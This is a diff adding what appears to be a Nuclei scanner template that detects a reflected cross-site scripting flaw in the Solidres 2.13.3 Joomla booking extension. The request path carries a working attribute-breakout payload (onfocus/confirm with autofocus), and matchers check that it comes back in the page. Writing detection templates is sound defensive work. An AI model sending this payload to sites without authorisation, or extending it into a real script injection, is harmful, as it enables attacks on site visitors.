@@ -1,0 +1,38 @@
+id: joomla-solidres-xss
+name: Joomla Solidres 2.13.3 - Cross-Site Scripting
+author: r3Y3r53
+severity: medium
+description: Joomla extension for Solidres - Online Booking System & Reservation Software is vulnerable to XSS in GET parameter 'show'.
+tags:
+- xss
+- joomla
+- unauth
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/51638
+- https://cxsecurity.com/issue/WLB-2023070080
+- https://cyberlegion.io/joomla-solidres-2-13-3-cross-site-scripting/
+info:
+  cwe-id: CWE-79
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /joomla/greenery_hub/index.php/en/hotels/reservations?location=d2tff&task=hub.search&ordering=score&direction=desc&type_id=0&show=db8ck%22onfocus=%22confirm(document.domain)%22autofocus=%22xwu0k
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - onfocus="confirm(document.domain)"autofocus
+    - com_solidres
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
